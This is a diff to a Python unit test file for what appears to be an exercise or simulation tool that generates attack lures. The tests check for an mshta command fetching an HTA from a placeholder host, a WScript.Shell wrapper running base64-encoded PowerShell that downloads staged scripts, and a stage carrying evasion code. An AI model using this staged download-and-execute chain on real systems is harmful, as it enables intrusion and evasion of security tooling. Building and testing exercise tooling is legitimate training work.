@@ -740,10 +740,13 @@ class FacilitatorTests(unittest.TestCase):
                     html = (root / 'index.html').read_text()
                     self.assertIn('mshta http://test.example.com/ttx/stage1.hta', html)
                     self.assertNotIn('powershell -w hidden', html)
-                    # stage1.hta is served with a VBScript wrapper
+                    # stage1.hta is served with a VBScript wrapper using -enc
                     hta = (root / 'stage1.hta').read_text()
                     self.assertIn('WScript.Shell', hta)
-                    self.assertIn('http://test.example.com/ttx/stage1.ps1', hta)
+                    self.assertIn('-enc ', hta)
+                    enc_match = hta.split('-enc ')[1].split('"')[0]
+                    decoded = base64.b64decode(enc_match).decode('utf-16-le')
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', decoded)
                     # Revert — HTA removed, powershell cradle restored
                     body = json.dumps({'flags': {'lolbin': False}}).encode()
                     req = Request(base + '/api/weaponization', data=body,
@@ -886,7 +889,10 @@ class FacilitatorTests(unittest.TestCase):
                     html = (root / 'index.html').read_text()
                     self.assertIn('mshta http://test.example.com/ttx/stage1.hta', html)
                     hta = (root / 'stage1.hta').read_text()
-                    self.assertIn('stage0.ps1', hta)
+                    self.assertIn('-enc ', hta)
+                    enc_match = hta.split('-enc ')[1].split('"')[0]
+                    decoded = base64.b64decode(enc_match).decode('utf-16-le')
+                    self.assertIn('stage0.ps1', decoded)
                     # stage0 carries the evasion; HTA just downloads it
                     stage0 = (root / 'stage0.ps1').read_text()
                     self.assertIn('msiInit', stage0)
